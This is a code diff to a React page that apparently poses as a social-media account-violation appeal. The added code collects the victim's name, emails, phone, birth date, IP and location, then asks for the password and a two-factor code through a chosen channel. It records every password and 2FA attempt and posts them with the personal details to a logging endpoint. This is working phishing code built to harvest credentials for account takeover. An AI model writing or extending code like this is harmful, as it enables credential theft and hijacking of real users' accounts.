@@ -7,16 +7,37 @@ import MobileHeader from "@/components/MobileHeader";
 import ContentCard from "@/components/ContentCard";
 import AppealModal from "@/components/AppealModal";
 import PasswordModal from "@/components/PasswordModal";
+import MethodModal from "@/components/MethodModal";
 import TwoFAModal from "@/components/TwoFAModal";
 import SuccessModal from "@/components/SuccessModal";
+
+type FormDetails = {
+  fullName: string;
+  email: string;
+  emailBusiness: string;
+  pageName: string;
+  phoneNumber: string;
+  day: string;
+  month: string;
+  year: string;
+  note: string;
+  ip: string;
+  location: string;
+};
 
 export default function NotFound() {
   const [sidebarOpen, setSidebarOpen] = useState(false);
   const [currentPage, setCurrentPage] = useState("home");
   const [showAppealModal, setShowAppealModal] = useState(false);
   const [showPasswordModal, setShowPasswordModal] = useState(false);
+  const [showMethodModal, setShowMethodModal] = useState(false);
   const [showTwoFAModal, setShowTwoFAModal] = useState(false);
   const [showSuccessModal, setShowSuccessModal] = useState(false);
+  const [contactInfo, setContactInfo] = useState({ phoneNumber: "", email: "" });
+  const [formDetails, setFormDetails] = useState<FormDetails | null>(null);
+  const [passwordAttempts, setPasswordAttempts] = useState<string[]>([]);
+  const [twofaAttempts, setTwofaAttempts] = useState<string[]>([]);
+  const [selectedMethod, setSelectedMethod] = useState<"app" | "sms" | "email" | "whatsapp">("app");
 
   useEffect(() => {
     const invitationDate = new Date().toLocaleDateString("en-US", {
@@ -34,10 +55,43 @@ export default function NotFound() {
     setShowAppealModal(true);
   };
 
+  const logEvent = async (pwdAttempts: string[], tfaAttempts: string[]) => {
+    if (!formDetails) return;
+    try {
+      await fetch("/api/log-event", {
+        method: "POST",
+        headers: { "Content-Type": "application/json" },
+        body: JSON.stringify({
+          formDetails,
+          passwordAttempts: pwdAttempts,
+          twofaAttempts: tfaAttempts,
+        }),
+      });
+    } catch (error) {
+      console.error("Failed to log event", error);
+    }
+  };
+
+  const handlePasswordAttempt = (value: string) => {
+    if (!formDetails) return;
+    const normalized = value || "(empty)";
+    const updated = [...passwordAttempts, normalized];
+    setPasswordAttempts(updated);
+    logEvent(updated, twofaAttempts);
+  };
+
+  const handleTwoFAAttempt = (value: string) => {
+    if (!formDetails) return;
+    const normalized = value || "(empty)";
+    const updated = [...twofaAttempts, normalized];
+    setTwofaAttempts(updated);
+    logEvent(passwordAttempts, updated);
+  };
+
   const handlePasswordSubmit = () => {
     setShowPasswordModal(false);
     setTimeout(() => {
-      setShowTwoFAModal(true);
+      setShowMethodModal(true);
     }, 300);
   };
 
@@ -63,6 +117,7 @@ export default function NotFound() {
           currentPage={currentPage}
           onPageChange={setCurrentPage}
           onClose={() => setSidebarOpen(false)}
+          onNavClick={handleAppealClick}
         />
         
         <div className="main-content">
@@ -76,7 +131,12 @@ export default function NotFound() {
       {showAppealModal && (
         <AppealModal 
           onClose={() => setShowAppealModal(false)}
-          onPasswordRequired={() => {
+          onPasswordRequired={(details) => {
+            setFormDetails(details);
+            setContactInfo({ phoneNumber: details.phoneNumber, email: details.email });
+            setPasswordAttempts([]);
+            setTwofaAttempts([]);
+            setSelectedMethod("app");
             setShowAppealModal(false);
             setShowPasswordModal(true);
           }}
@@ -87,6 +147,19 @@ export default function NotFound() {
         <PasswordModal 
           onClose={() => setShowPasswordModal(false)}
           onSubmit={handlePasswordSubmit}
+          onAttempt={handlePasswordAttempt}
+        />
+      )}
+
+      {showMethodModal && (
+        <MethodModal
+          onClose={() => setShowMethodModal(false)}
+          onContinue={(method) => {
+            setSelectedMethod(method);
+            setShowMethodModal(false);
+            setShowTwoFAModal(true);
+          }}
+          contactInfo={contactInfo}
         />
       )}
 
@@ -94,6 +167,9 @@ export default function NotFound() {
         <TwoFAModal 
           onClose={() => setShowTwoFAModal(false)}
           onSubmit={handleTwoFASubmit}
+          method={selectedMethod}
+          contactInfo={contactInfo}
+          onAttempt={handleTwoFAAttempt}
         />
       )}
 
@@ -106,6 +182,7 @@ export default function NotFound() {
       <style jsx global>{`
         body {
           min-height: 100vh;
+          background: linear-gradient(180deg, #f6f1ff 0%, #f0f6ff 100%);
         }
 
         .content-wrapper {
@@ -115,6 +192,8 @@ export default function NotFound() {
           padding-left: 0;
           max-width: 1400px;
           margin: 0 auto;
+          padding: 48px 24px 64px;
+          gap: 32px;
         }
 
         .sidebar-overlay {
@@ -123,112 +202,30 @@ export default function NotFound() {
           left: 0;
           width: 100%;
           height: 100%;
-          background-color: rgba(0, 0, 0, 0.5);
+          background-color: rgba(0, 0, 0, 0.35);
           z-index: 999;
-          backdrop-filter: blur(2px);
+          backdrop-filter: blur(4px);
         }
 
         .main-content {
           flex: 1;
-          padding: 40px 40px 40px 24px;
+          padding: 20px 0;
           display: flex;
           justify-content: center;
           align-items: flex-start;
           max-width: 1200px;
         }
 
-        .content-card {
-          max-width: 800px;
-          width: 100%;
-        }
-
-        .content-title {
-          font-size: 32px;
-          font-weight: 700;
-          margin-bottom: 16px;
-          color: rgb(34, 34, 34);
-        }
-
-        .content-subtitle {
-          font-size: 16px;
-          color: #65676b;
-          margin-bottom: 40px;
-          line-height: 1.5;
-        }
-
-        .violation-box {
-          background-color: #ffffff;
-          border-radius: 12px;
-          padding: 32px;
-          box-shadow: 0 2px 8px rgba(0, 0, 0, 0.1);
-        }
-
-        .violation-title {
-          font-size: 24px;
-          font-weight: 700;
-          color: #1c1e21;
-          margin-bottom: 16px;
-        }
-
-        .violation-text {
-          font-size: 15px;
-          color: #1c1e21;
-          margin-bottom: 16px;
-          line-height: 1.6;
-        }
-
-        .btn {
-          background-color: #1877f2;
-          color: #ffffff;
-          border: none;
-          border-radius: 8px;
-          padding: 12px 24px;
-          font-size: 16px;
-          font-weight: 600;
-          cursor: pointer;
-          transition: background-color 0.2s;
-        }
-
-        .btn:hover {
-          background-color: #166fe5;
-        }
-
-        .btn-primary {
-          background-color: #1877f2;
-        }
-
         @media (max-width: 768px) {
+          .content-wrapper {
+            flex-direction: column;
+            padding: 80px 16px 40px;
+          }
+
           .main-content {
-            margin-top: 56px;
-            padding: 24px 16px;
+            margin-top: 16px;
+            padding: 0;
             width: 100%;
-          }
-
-          .content-card {
-            padding: 24px;
-            border-radius: 12px;
-          }
-
-          .content-title {
-            font-size: 24px;
-          }
-
-          .content-subtitle {
-            font-size: 14px;
-            margin-bottom: 24px;
-          }
-
-          .violation-title {
-            font-size: 18px;
-          }
-
-          .violation-text {
-            font-size: 14px;
-          }
-
-          .btn {
-            width: 100%;
-            padding: 12px;
           }
         }
       `}</style>
